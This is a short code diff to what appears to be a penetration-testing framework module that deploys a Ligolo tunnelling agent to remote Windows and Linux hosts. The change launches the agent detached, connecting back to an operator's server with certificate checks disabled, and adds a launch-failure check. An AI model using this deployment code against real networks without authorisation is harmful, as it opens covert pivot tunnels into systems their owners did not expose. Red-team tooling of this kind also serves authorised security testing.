@@ -186,10 +186,15 @@ class LigoloDeployModule(BaseModule):
             else:
                 exec_cmd.extend(["-p", password])
 
-            exec_cmd.extend(["-x", f"{remote_path} -connect {ligolo_server} -ignore-cert"])
+            # The agent is long-lived. Detach it from the NXC command shell so
+            # a healthy tunnel does not make the deployment command time out.
+            exec_cmd.extend(["-x", f'cmd /c start "" /b {remote_path} -connect {ligolo_server} -ignore-cert'])
 
             self.log("Executing Ligolo agent...")
             exec_result = subprocess.run(exec_cmd, capture_output=True, text=True, timeout=60)
+
+            if exec_result.returncode != 0:
+                return {"success": False, "error": "Agent launch failed"}
 
             self.log("Ligolo agent deployed successfully", "success")
             return {
@@ -223,7 +228,7 @@ class LigoloDeployModule(BaseModule):
         result = deploy_over_ssh(
             self, host=rhost, username=username, local_file=local_file,
             remote_path="/tmp/ligolo-agent",
-            arguments=["-connect", str(ligolo_server)],
+            arguments=["-connect", str(ligolo_server), "-ignore-cert"],
             execute=True, background=True, timeout=60,
         )
         result.setdefault("method", "ssh")
